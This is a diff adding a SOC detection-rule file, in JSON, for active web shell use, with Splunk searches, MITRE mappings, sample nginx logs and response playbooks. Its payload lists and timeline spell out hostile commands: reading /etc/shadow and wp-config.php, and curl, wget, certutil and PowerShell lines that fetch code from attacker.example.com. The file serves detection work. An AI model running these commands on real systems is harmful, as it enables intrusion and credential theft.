@@ -1,0 +1,494 @@
+{
+  "rule_metadata": {
+    "rule_id": "WEB-SHELL-002",
+    "rule_name": "Web Shell Access and Command Execution Detected",
+    "description": "Detects ongoing interaction with an already-deployed web shell on a public-facing web application by identifying repeated requests to suspicious script paths containing command-execution-style parameters, unusual request patterns, and response characteristics consistent with command output rather than normal page content.",
+    "category": "Web Application Attack",
+    "severity": "Critical",
+    "confidence": "High",
+    "data_source": "Nginx Access Logs",
+    "additional_data_sources": [
+      "Application server logs (PHP-FPM, Node.js, Tomcat)",
+      "EDR/Sysmon process-creation logs on the web server host",
+      "Web Application Firewall (WAF) logs",
+      "Network flow / egress proxy logs from the web server host"
+    ],
+    "status": "active",
+    "version": "1.0",
+    "author": "SOC Detection Engineering",
+    "creation_date": "2026-07-29",
+    "last_updated": "2026-07-29"
+  },
+
+  "dashboard": {
+    "widget_title": "Web Shell Access / Command Execution",
+    "severity_color": "red",
+    "primary_stat": "count of distinct source IPs actively interacting with a suspected web shell per 24h",
+    "secondary_stats": [
+      "top accessed suspicious script paths",
+      "count of requests containing command-execution parameters (cmd=, c=, x=, exec=)",
+      "count of correlated child-process creations on the web server host",
+      "count of outbound connections initiated by the web server process following shell access"
+    ],
+    "recommended_visualizations": [
+      "Time chart: web shell interaction volume over last 24h/7d",
+      "Top 10 table: source_ip, script_path, request_count, correlated_process_count",
+      "Geo map: source IP geolocation for shell interaction",
+      "Timeline: web request to shell path correlated with EDR process-creation events"
+    ],
+    "suggested_spl": "index=web sourcetype=nginx:plus:access (uri_query=\"*cmd=*\" OR uri_query=\"*exec=*\" OR uri_query=\"*shell_exec*\") | timechart span=1h count by src_ip, uri_path",
+    "drill_down_fields": ["src_ip", "uri_path", "uri_query", "status", "http_user_agent"]
+  },
+
+  "ai_context": {
+    "purpose": "Guidance for the AI model on how to reason about alerts matched to this rule when assisting a SOC analyst.",
+    "reasoning_priorities": [
+      "Prioritize correlating web request timestamps to the suspicious path with EDR/Sysmon process-creation events on the same host in the same second — this is the strongest possible confirmation that the request actually executed a command",
+      "Treat any correlated child process spawned by the web server user (w3wp.exe, php-fpm, nginx, httpd spawning cmd.exe, powershell.exe, /bin/sh, /bin/bash) as definitive confirmation of an active web shell, not merely a suspicious pattern",
+      "Distinguish this rule (interaction with an already-placed shell) from WEB-SHELL-001 (the upload event itself) and WEB-SHELL-003 (matching a known shell's static signature) — this rule is about behavioral/runtime evidence of usage",
+      "Always check for an authorized scanning/pentest exception, but do not delay containment recommendations given Critical severity",
+      "Prefer citing specific fields (src_ip, uri_path, uri_query, correlated process name/command line) from the actual event over generic statements",
+      "When evidence is incomplete, explicitly state what additional log/data source is needed (see evidence_requirements) rather than guessing"
+    ],
+    "output_expectations": [
+      "State a verdict (true positive / false positive / needs more data) with a confidence level",
+      "Reference the relevant MITRE techniques (T1505.003 and T1059) and tactics (TA0003 and TA0002) in the explanation",
+      "Recommend the next concrete investigation_steps or response_actions rather than only describing the attack theoretically, prioritizing immediate containment guidance given the Critical severity"
+    ]
+  },
+
+  "llm_context": "This document describes detection rule WEB-SHELL-002, which fires on evidence of active interaction with a web shell already present on a public-facing web application — repeated requests to a suspicious script path carrying command-execution-style parameters (cmd=, c=, x=, exec=), combined with response characteristics inconsistent with normal application pages (short, plaintext, command-output-like bodies) and, where EDR telemetry is available, a correlated child process spawned by the web server user at the same timestamp. It maps to MITRE ATT&CK T1505.003 (Server Software Component: Web Shell, Persistence/TA0003) for the shell's presence and T1059 (Command and Scripting Interpreter, Execution/TA0002) for each command run through it. This rule is distinct from WEB-SHELL-001 (which detects the upload/installation event) and WEB-SHELL-003 (which matches known shell file signatures/tool families) — WEB-SHELL-002 is about detecting ongoing, active usage of a shell that may already have evaded upload-time detection. Any confirmed hit on this rule should be treated as an active, ongoing compromise requiring immediate isolation of the host, not merely a historical artifact. Use the investigation_steps, analyst_questions, and response_actions sections to drive the next actions, and the incident_response_playbook for full lifecycle handling.",
+
+  "mitre_attack": {
+    "tactic": {
+      "id": "TA0002",
+      "name": "Execution",
+      "description": "The adversary is trying to run malicious code. Execution consists of techniques that result in adversary-controlled code running on a local or remote system."
+    },
+    "technique": {
+      "id": "T1059",
+      "name": "Command and Scripting Interpreter",
+      "description": "Adversaries may abuse command and script interpreters to execute commands, scripts, or binaries. These interfaces and languages provide ways of interacting with computer systems and are a common feature across many different platforms.",
+      "url": "https://attack.mitre.org/techniques/T1059/"
+    },
+    "related_techniques": [
+      {
+        "id": "T1505.003",
+        "name": "Server Software Component: Web Shell",
+        "relevance": "The command execution detected by this rule is being channeled through a previously installed web shell, which is the persistence mechanism providing the attacker's access."
+      },
+      {
+        "id": "T1082",
+        "name": "System Information Discovery",
+        "relevance": "The first commands run through a newly-accessed web shell are typically discovery commands (whoami, uname -a, systeminfo, ipconfig/ifconfig) to fingerprint the compromised host."
+      },
+      {
+        "id": "T1105",
+        "name": "Ingress Tool Transfer",
+        "relevance": "Web shells are frequently used to download additional tools or payloads onto the compromised host (e.g., via curl/wget/certutil commands issued through the shell)."
+      }
+    ],
+    "cwe_mapping": [
+      {
+        "id": "CWE-78",
+        "name": "Improper Neutralization of Special Elements used in an OS Command ('OS Command Injection')"
+      }
+    ]
+  },
+
+  "splunk_detection": {
+    "correlation_search_name": "WEB-SHELL-002 - Active Web Shell Interaction Detected",
+    "search": "index=web sourcetype=nginx:plus:access (uri_query=\"*cmd=*\" OR uri_query=\"*exec=*\" OR uri_query=\"*shell_exec*\" OR uri_query=\"*passthru*\" OR uri_query=\"*system(*\") | stats count min(_time) as first_seen max(_time) as last_seen values(uri_path) as paths by src_ip | where count >= 1 | eval technique=\"T1059\"",
+    "schedule": "*/2 * * * * (every 2 minutes)",
+    "earliest_latest": "earliest=-2m latest=now",
+    "throttling": "No suppression — escalate on first match given Critical severity; deduplicate only exact repeat events within 30 seconds",
+    "alert_action": "Notable event in Splunk ES; severity mapped to Critical; auto-page on-call SOC analyst and open an incident ticket immediately",
+    "risk_score_contribution": 95,
+    "required_lookups": ["known_scanner_ips.csv (allow-list of authorized pentest/scanner source IPs)", "edr_process_events (join lookup for host correlation)"]
+  },
+
+  "attack_description": "Web Shell Access and Command Execution refers to the ongoing use of a web shell that has already been placed on a compromised web server (via WEB-SHELL-001 exploitation, a supply-chain compromise, or an attack that predates current monitoring). Rather than detecting the moment of upload, this rule focuses on runtime evidence of an attacker actively interacting with the shell: requests carrying command-execution parameters, abnormal response characteristics (short/plaintext bodies resembling command output), and, when EDR telemetry is correlated, an actual OS process spawned by the web server under the attacker's direction.",
+
+  "attack_objective": [
+    "Execute arbitrary operating system commands on the compromised web server through the previously installed web shell",
+    "Perform system and network reconnaissance from inside the compromised host (whoami, ipconfig/ifconfig, net user, systeminfo)",
+    "Download and execute additional tooling (reverse shells, credential dumpers, ransomware) using the shell as the initial access point",
+    "Search the file system for credentials, configuration files, or sensitive data reachable from the web server",
+    "Pivot to internal systems reachable from the web server's network position",
+    "Maintain and verify ongoing access to the compromised host across multiple sessions"
+  ],
+
+  "attacker_behavior": {
+    "summary": "Once a web shell is in place (via prior exploitation or handed off from another actor), the attacker returns periodically to issue commands through it, typically starting with reconnaissance and escalating to tool deployment or data theft.",
+    "typical_sequence": [
+      "Attacker requests the known or rediscovered web shell path, often appending a command parameter (e.g., ?cmd=whoami) to verify the shell is still functional",
+      "Attacker runs basic system/network reconnaissance commands (whoami, id, uname -a, systeminfo, ipconfig /all, net user, netstat -an) to reassess the host and environment",
+      "Attacker searches the file system for configuration files, credentials, or database connection strings (e.g., find / -name '*.env', dir /s web.config)",
+      "Attacker uses the shell to download additional payloads (curl, wget, certutil -urlcache, powershell -c IWR) and executes them for a more capable foothold (reverse shell, C2 agent)",
+      "Attacker may use the shell to attempt privilege escalation commands or search for locally cached credentials",
+      "Attacker returns to the same shell path across multiple sessions over hours/days/weeks, sometimes from different source IPs, to maintain access"
+    ],
+    "tooling_commonly_observed": [
+      "weevely client for interacting with PHP-based web shells",
+      "Custom browser-based interaction (manually typed URL parameters)",
+      "Automated C2 frameworks that treat the web shell as an HTTP-based agent channel",
+      "curl/wget/certutil/PowerShell invoked through the shell for secondary payload retrieval"
+    ]
+  },
+
+  "attack_lifecycle": [
+    {
+      "stage": "Reconnaissance",
+      "detail": "Not applicable to this rule directly; this stage occurred prior, during the original compromise that placed the web shell."
+    },
+    {
+      "stage": "Weaponization",
+      "detail": "Not applicable directly; the web shell itself was weaponized and delivered in a prior compromise (see WEB-SHELL-001/003)."
+    },
+    {
+      "stage": "Delivery",
+      "detail": "Not applicable directly; delivery already occurred. This rule detects usage of an already-delivered artifact."
+    },
+    {
+      "stage": "Exploitation",
+      "detail": "Each HTTP request to the shell path with a command parameter constitutes a new exploitation event — the web server executes the attacker's command via the shell's code path."
+    },
+    {
+      "stage": "Installation",
+      "detail": "The shell is already installed; additional installation may occur if the attacker uses this session to deploy further backdoors or persistence mechanisms."
+    },
+    {
+      "stage": "Command and Control",
+      "detail": "The web shell itself functions as the C2 channel: each HTTP request/response pair is effectively a C2 beacon and command-response cycle."
+    },
+    {
+      "stage": "Actions on Objectives",
+      "detail": "Data theft, credential harvesting, lateral movement, or deployment of additional malware/ransomware executed through the shell's command interface."
+    }
+  ],
+
+  "attack_timeline": [
+    {
+      "time_offset": "T+0:00:00",
+      "event": "Source IP 45.33.32.156 (different from the original upload IP, suggesting shell access has been shared/sold or reused across sessions) requests /uploads/avatars/shell.php.jpg?cmd=whoami."
+    },
+    {
+      "time_offset": "T+0:00:02",
+      "event": "EDR telemetry on the web server host records php-fpm spawning /bin/sh -c whoami at the identical timestamp, confirming active command execution."
+    },
+    {
+      "time_offset": "T+0:01:30",
+      "event": "Source issues a follow-up request with cmd=cat+/var/www/html/wp-config.php, retrieving database credentials from the configuration file."
+    },
+    {
+      "time_offset": "T+0:04:00",
+      "event": "Source issues cmd=curl+http://45.33.32.156/agent.sh+-o+/tmp/agent.sh, downloading a secondary payload onto the host."
+    },
+    {
+      "time_offset": "T+0:04:45",
+      "event": "EDR records execution of /tmp/agent.sh followed by an outbound TCP connection from the web server host to 45.33.32.156 on port 4444, indicating a reverse shell / C2 channel has been established beyond the original web shell."
+    }
+  ],
+
+  "common_payloads": {
+    "command_execution_query_parameters": [
+      "?cmd=whoami",
+      "?cmd=id",
+      "?c=uname+-a",
+      "?x=cat+/etc/passwd",
+      "?exec=netstat+-an",
+      "?cmd=powershell+-nop+-c+IEX(New-Object+Net.WebClient).DownloadString('http://attacker.example.com/p.ps1')"
+    ],
+    "reconnaissance_commands_observed": [
+      "whoami",
+      "id",
+      "uname -a",
+      "systeminfo",
+      "ipconfig /all",
+      "ifconfig",
+      "net user",
+      "netstat -an",
+      "ps aux"
+    ],
+    "credential_and_file_search_commands": [
+      "cat /var/www/html/wp-config.php",
+      "cat /etc/shadow",
+      "find / -name '*.env' 2>/dev/null",
+      "type C:\\inetpub\\wwwroot\\web.config",
+      "grep -r 'password' /var/www/"
+    ],
+    "tool_download_commands": [
+      "curl http://attacker.example.com/agent.sh -o /tmp/agent.sh",
+      "wget http://attacker.example.com/agent.sh -O /tmp/agent.sh",
+      "certutil -urlcache -f http://attacker.example.com/agent.exe agent.exe",
+      "powershell -nop -c IEX(New-Object Net.WebClient).DownloadString('http://attacker.example.com/p.ps1')"
+    ]
+  },
+
+  "attack_patterns": [
+    "Repeated requests to the same non-standard script path from one or more source IPs over an extended period (hours to weeks)",
+    "Query parameters consistent with command-execution interfaces (cmd=, c=, x=, exec=, cx=) regardless of the specific web shell's naming convention",
+    "Short, plaintext response bodies inconsistent with the site's normal HTML/JSON/JS content, resembling raw command output",
+    "A correlated OS process spawned by the web server's service account at the identical timestamp of the HTTP request (the strongest confirmation signal, requires EDR/Sysmon)",
+    "Sequential commands progressing from reconnaissance (whoami, systeminfo) to file access (cat/type of config files) to tool download (curl/wget/certutil/PowerShell)",
+    "Outbound network connections initiated by the web server process shortly after a shell interaction, especially to previously unseen external IPs",
+    "Access to the shell path from multiple, geographically inconsistent source IPs over time (shell being reused, shared, or sold to other actors)"
+  ],
+
+  "expected_nginx_logs": {
+    "log_format_reference": "combined log format: $remote_addr - $remote_user [$time_local] \"$request\" $status $body_bytes_sent \"$http_referer\" \"$http_user_agent\"",
+    "sample_entries": [
+      "45.33.32.156 - - [29/Jul/2026:20:00:00 +0000] \"GET /uploads/avatars/shell.php.jpg?cmd=whoami HTTP/1.1\" 200 15 \"-\" \"python-requests/2.31.0\"",
+      "45.33.32.156 - - [29/Jul/2026:20:01:30 +0000] \"GET /uploads/avatars/shell.php.jpg?cmd=cat+/var/www/html/wp-config.php HTTP/1.1\" 200 2210 \"-\" \"python-requests/2.31.0\"",
+      "45.33.32.156 - - [29/Jul/2026:20:04:00 +0000] \"GET /uploads/avatars/shell.php.jpg?cmd=curl+http://45.33.32.156/agent.sh+-o+/tmp/agent.sh HTTP/1.1\" 200 0 \"-\" \"python-requests/2.31.0\""
+    ],
+    "notes": "The response body size for shell interaction requests is typically very small (command output) or highly variable depending on the command, and consistently differs from the size distribution of the site's legitimate pages — this is a useful baseline anomaly signal even without visibility into the query parameter content. Because the shell path itself may not resemble a typical script name, correlating repeated hits on the exact same non-standard path with varying query strings from one or more sources is often more reliable than static keyword matching alone."
+  },
+
+  "expected_splunk_fields": {
+    "sourcetype": "nginx:plus:access | access_combined",
+    "cim_data_model": "Web, Endpoint (for EDR correlation)",
+    "key_fields": [
+      "src_ip / src",
+      "dest_ip / dest",
+      "http_method",
+      "url / uri_path",
+      "uri_query",
+      "status / http_status_code",
+      "bytes_out / bytes",
+      "http_user_agent",
+      "process_name / parent_process_name (EDR/Sysmon field)",
+      "process_command_line (EDR/Sysmon field)",
+      "_time",
+      "sourcetype",
+      "index (typically 'web' or 'endpoint')"
+    ],
+    "example_spl_search": "index=web sourcetype=nginx:plus:access (uri_query=\"*cmd=*\" OR uri_query=\"*exec=*\") | stats count values(src_ip) as sources values(uri_query) as commands by uri_path | sort -count",
+    "example_spl_search_secondary": "index=endpoint sourcetype=sysmon EventCode=1 (parent_process_name=\"*php-cgi*\" OR parent_process_name=\"*w3wp.exe*\" OR parent_process_name=\"*nginx*\" OR parent_process_name=\"*httpd*\") (process_name=\"*cmd.exe*\" OR process_name=\"*powershell.exe*\" OR process_name=\"*/bin/sh*\" OR process_name=\"*/bin/bash*\") | table _time host parent_process_name process_name process_command_line"
+  },
+
+  "indicators_of_compromise": [
+    "Repeated requests to the same non-standard script path over an extended time window from one or more source IPs",
+    "Query parameters matching common web shell command-execution conventions (cmd=, c=, x=, exec=)",
+    "Abnormally small or highly variable response body sizes for the shell path compared to the rest of the site",
+    "EDR/Sysmon events showing the web server process (nginx, httpd, php-fpm, w3wp.exe, java) spawning a command interpreter (cmd.exe, powershell.exe, /bin/sh, /bin/bash) as a child process",
+    "Outbound network connections from the web server host to previously unseen external IPs shortly after a shell interaction",
+    "New files, scheduled tasks, or additional persistence mechanisms created by the web server's service account",
+    "Access to the shell path from multiple, geographically inconsistent source IPs over its lifetime"
+  ],
+
+  "true_positive_indicators": [
+    "EDR/Sysmon confirms a command interpreter or OS command was spawned by the web server process at the exact same timestamp as the suspicious HTTP request",
+    "Response content for the suspicious request is confirmed (via WAF/application body logging) to be raw command output rather than application-rendered content",
+    "The requested path is confirmed not to correspond to any legitimate application route/controller",
+    "Sequential commands show a clear reconnaissance-to-exploitation progression (system info, then credential file access, then tool download)",
+    "Outbound connection from the web server host to an external IP immediately follows a tool-download command issued through the shell"
+  ],
+
+  "false_positive_indicators": [
+    "Security scanning conducted by an authorized internal vulnerability assessment or penetration testing team actively demonstrating shell access as part of an approved engagement (verify against change management / pentest schedule)",
+    "A legitimate application feature that happens to accept a parameter named similarly (cmd=, exec=) but is confirmed via code review to not perform OS command execution",
+    "Internal red team exercise using a deliberately planted web shell for a sanctioned adversary-emulation test (verify against red team calendar)",
+    "Monitoring/health-check scripts that intentionally probe known former-vulnerability paths to confirm they remain patched/inaccessible (typically return 403/404, not shell-like output)"
+  ],
+
+  "confidence_rules": [
+    {
+      "condition": "EDR/Sysmon confirms a correlated child process spawned by the web server at the same timestamp as the HTTP request",
+      "confidence": "High (treat as confirmed active compromise)"
+    },
+    {
+      "condition": "Response body confirmed via body logging to contain raw command output",
+      "confidence": "High"
+    },
+    {
+      "condition": "Repeated requests with command-style parameters to a non-standard path, but no EDR telemetry available to confirm process execution",
+      "confidence": "Medium-High"
+    },
+    {
+      "condition": "Source IP/session matches an approved, scheduled red team or penetration test exercise",
+      "confidence": "Low (likely a sanctioned exercise, still verify scope)"
+    },
+    {
+      "condition": "Parameter name coincidentally matches (cmd=, exec=) but the path is a confirmed legitimate application route with no command execution capability",
+      "confidence": "Low (likely false positive)"
+    }
+  ],
+
+  "evidence_requirements": [
+    "Full raw HTTP request (path and query string) for each suspicious interaction, with timestamps",
+    "Response body content or size for each request, ideally via WAF/application-layer body logging",
+    "EDR/Sysmon process-creation events (parent process, child process, command line) from the web server host for the same time window",
+    "Network connection logs (EDR or network flow/proxy) from the web server host for the same time window",
+    "A copy or hash of the underlying shell file on disk, if still present, for correlation with WEB-SHELL-003 known signatures",
+    "Source IP reputation/threat intel lookup results for all IPs observed interacting with the path",
+    "Confirmation of whether the requested path corresponds to any legitimate, documented application route"
+  ],
+
+  "investigation_steps": [
+    "1. Confirm the requested path does not correspond to a legitimate, documented application route or controller",
+    "2. Pull the full history of requests to this path across all source IPs and the full available log retention window to determine how long the shell has been active",
+    "3. Correlate each request timestamp with EDR/Sysmon process-creation events on the web server host to confirm whether a command interpreter was actually spawned",
+    "4. If process execution is confirmed, review the full process tree and command lines executed to reconstruct exactly what the attacker did",
+    "5. Check network connection logs from the host for outbound connections coinciding with or following shell interactions, especially after any tool-download commands",
+    "6. Retrieve and hash the underlying shell file from disk (in an isolated manner) for correlation against known web shell signatures (see WEB-SHELL-003)",
+    "7. Determine all source IPs that have interacted with the shell over its lifetime and assess whether access has been shared/sold to multiple actors",
+    "8. Identify what credentials, data, or files were accessed or exfiltrated based on the commands executed",
+    "9. Check for any additional persistence mechanisms (new scheduled tasks, cron jobs, additional web shells, new user accounts) established during the session",
+    "10. Given Critical severity and confirmed active compromise, immediately proceed to incident_response_playbook containment rather than continuing pure investigation in isolation",
+    "11. Document the full command history, process tree, and network activity for the incident record and any required breach notification assessment"
+  ],
+
+  "analyst_questions": [
+    "Is there EDR/Sysmon telemetry confirming an actual OS process was spawned by the web server at the time of this request?",
+    "How long has this shell path been actively used, and by how many distinct source IPs?",
+    "What commands were executed, and do they show reconnaissance, credential access, tool download, or destructive actions?",
+    "Did the web server host make any outbound network connections following shell interaction, and to what destinations?",
+    "Does the underlying shell file match a known signature (see WEB-SHELL-003), which might indicate a specific threat actor or toolkit?",
+    "What credentials, data, or systems are now considered compromised based on the commands executed through the shell?",
+    "Is this confirmed to be an authorized red team/pentest exercise rather than a genuine compromise?",
+    "Has the host already been isolated, and if not, why not, given the Critical severity of confirmed active shell usage?"
+  ],
+
+  "severity_rationale": "Rated Critical because this rule fires on evidence of active, ongoing command execution through an already-installed web shell — this is not a potential or attempted attack but confirmed or highly likely realized compromise, providing the attacker with a live remote command execution capability on the host. Every additional minute of unaddressed access increases the risk of data theft, lateral movement, and additional persistence mechanisms being established.",
+
+  "business_impact": [
+    "Active, ongoing unauthorized command execution on the web server, with immediate risk of data theft, credential harvesting, and lateral movement",
+    "Potential compromise of any credentials or systems reachable from the web server host during the active session",
+    "Risk of additional malware or ransomware deployment via tool-download commands issued through the shell",
+    "Severe reputational and regulatory exposure if customer data is confirmed accessed during the active compromise window",
+    "Significant incident response and remediation costs, likely including full host reimaging and broader environment review for lateral movement"
+  ],
+
+  "recommended_mitigations": {
+    "secure_development": [
+      "Eliminate the root-cause vulnerability that allowed the shell to be placed (see WEB-SHELL-001 mitigations for upload-based placement, or the relevant exploitation rule for other vectors)",
+      "Ensure application code performs no dynamic execution of user-controlled input (eval, system, exec) anywhere in the codebase",
+      "Apply the principle of least privilege to the web server's service account so that even a successfully executing shell has minimal capability"
+    ],
+    "network_and_perimeter": [
+      "Restrict outbound network connectivity from web server hosts to only explicitly required destinations, preventing tool download and C2 callback via the shell",
+      "Deploy a Web Application Firewall (WAF) capable of detecting and blocking command-execution-style parameters on unexpected paths"
+    ],
+    "monitoring_and_detection": [
+      "Deploy EDR/Sysmon on all web server hosts with process-creation and network-connection logging, and forward telemetry to the SIEM for correlation with web logs",
+      "Alert on any command interpreter (cmd.exe, powershell.exe, /bin/sh, /bin/bash) spawned by a web server process as a near-certain indicator of a web shell",
+      "Baseline normal response size/timing distributions per endpoint to make anomalous shell-interaction traffic easier to spot"
+    ],
+    "governance": [
+      "Maintain an incident response runbook specifically for confirmed web shell compromise, including host isolation and credential rotation steps",
+      "Conduct regular purple-team exercises simulating web shell deployment and usage to validate detection and response readiness",
+      "Follow CISA and Microsoft published web shell detection and eradication guidance during remediation"
+    ]
+  },
+
+  "mitre_mitigations": [
+    {
+      "id": "M1038",
+      "name": "Execution Prevention",
+      "application": "Prevent the web server process from spawning command interpreters at all (via application allow-listing/sandboxing) so that even a present web shell cannot execute OS commands."
+    },
+    {
+      "id": "M1030",
+      "name": "Network Segmentation",
+      "application": "Restrict outbound connectivity from the web server host to prevent tool download and command-and-control callbacks issued through the shell."
+    },
+    {
+      "id": "M1040",
+      "name": "Behavior Prevention on Endpoint",
+      "application": "Deploy EDR capable of blocking or alerting immediately when a web server process spawns an unexpected child process such as a shell interpreter."
+    },
+    {
+      "id": "M1047",
+      "name": "Audit",
+      "application": "Regularly audit web server hosts for unauthorized files, processes, and persistence mechanisms to catch shells that evaded upload-time detection."
+    }
+  ],
+
+  "response_actions": [
+    "Immediately isolate the affected host from the network (or apply restrictive firewall rules) to cut off the attacker's active access while preserving evidence",
+    "Do not simply delete the shell file without first capturing forensic evidence (file copy/hash, process tree, network connections)",
+    "Rotate all credentials and secrets accessible to the web server process immediately",
+    "Review and terminate any attacker-established persistence (new processes, scheduled tasks, additional web shells, new accounts)",
+    "Block all source IPs observed interacting with the shell at the network perimeter",
+    "Escalate immediately to Incident Response leadership — this rule represents confirmed or near-certain active compromise, not a potential attempt",
+    "Begin a broader compromise assessment across the environment for lateral movement, given the confirmed remote code execution capability the attacker held"
+  ],
+
+  "incident_response_playbook": {
+    "preparation": [
+      "Ensure EDR/Sysmon telemetry from all web server hosts is enabled and forwarded to the SIEM alongside web access logs, with reliable time synchronization for cross-correlation",
+      "Maintain a pre-approved host isolation and credential rotation runbook specifically for confirmed web shell incidents"
+    ],
+    "identification": [
+      "Confirm active command execution via EDR/Sysmon correlation with the suspicious HTTP requests",
+      "Determine the full scope: duration of access, number of distinct source IPs, and commands executed"
+    ],
+    "containment": [
+      "Isolate the affected host from the network immediately",
+      "Block all observed source IPs at the firewall/WAF",
+      "Rotate all credentials and secrets accessible to the compromised host"
+    ],
+    "eradication": [
+      "Remove the web shell and any additional persistence mechanisms discovered during investigation",
+      "Remediate the root-cause vulnerability that allowed the shell to be placed",
+      "Scan the broader environment for evidence of lateral movement originating from the compromised host"
+    ],
+    "recovery": [
+      "Rebuild or restore the affected host from a known-good image rather than attempting in-place cleanup alone",
+      "Reconnect the host to the network only after confirming remediation via code review, retesting, and a clean EDR scan",
+      "Monitor the environment closely for signs of continued attacker access via alternate persistence mechanisms"
+    ],
+    "post_incident": [
+      "Conduct a full post-incident review covering initial compromise vector, dwell time, and attacker actions",
+      "Determine data breach notification requirements with legal/compliance teams given confirmed remote code execution and potential data access",
+      "Update detection content and host-hardening baselines based on lessons learned from this specific compromise"
+    ]
+  },
+
+  "detection_recommendations": [
+    "Prioritize deploying EDR/Sysmon telemetry correlation for this rule above all other signals — process-creation correlation is dramatically more reliable than URL/query-string pattern matching alone",
+    "Maintain a continuously updated baseline of legitimate application routes so that any request to an undocumented path can be flagged as suspicious regardless of query string content",
+    "Correlate this rule with WEB-SHELL-001 (upload) and WEB-SHELL-003 (known signatures) to build a complete picture of shell lifecycle from installation through active use",
+    "Alert on any outbound network connection from a web server process immediately following a suspicious request, even if the request itself does not match a known command-parameter pattern",
+    "Periodically hunt for shells that may have evaded real-time detection by reviewing web logs for path/response-size anomalies over longer time windows (weeks to months)"
+  ],
+
+  "references": [
+    {
+      "source": "MITRE ATT&CK",
+      "title": "T1059 - Command and Scripting Interpreter",
+      "url": "https://attack.mitre.org/techniques/T1059/"
+    },
+    {
+      "source": "MITRE ATT&CK",
+      "title": "T1505.003 - Server Software Component: Web Shell",
+      "url": "https://attack.mitre.org/techniques/T1505/003/"
+    },
+    {
+      "source": "MITRE ATT&CK",
+      "title": "TA0002 - Execution",
+      "url": "https://attack.mitre.org/tactics/TA0002/"
+    },
+    {
+      "source": "MITRE CWE",
+      "title": "CWE-78: Improper Neutralization of Special Elements used in an OS Command ('OS Command Injection')",
+      "url": "https://cwe.mitre.org/data/definitions/78.html"
+    },
+    {
+      "source": "CISA / NSA",
+      "title": "Detect and Prevent Web Shell Malware",
+      "url": "https://www.cisa.gov/news-events/alerts/2020/07/21/nsa-releases-guidance-detecting-web-shell-malware"
+    },
+    {
+      "source": "Microsoft",
+      "title": "Web Shell Attacks Continue to Rise - Microsoft Security Blog",
+      "url": "https://www.microsoft.com/en-us/security/blog/2021/02/11/web-shell-attacks-continue-to-rise/"
+    },
+    {
+      "source": "OWASP",
+      "title": "OWASP Top 10 2021 - A03:2021 Injection",
+      "url": "https://owasp.org/Top10/A03_2021-Injection/"
+    }
+  ]
+}
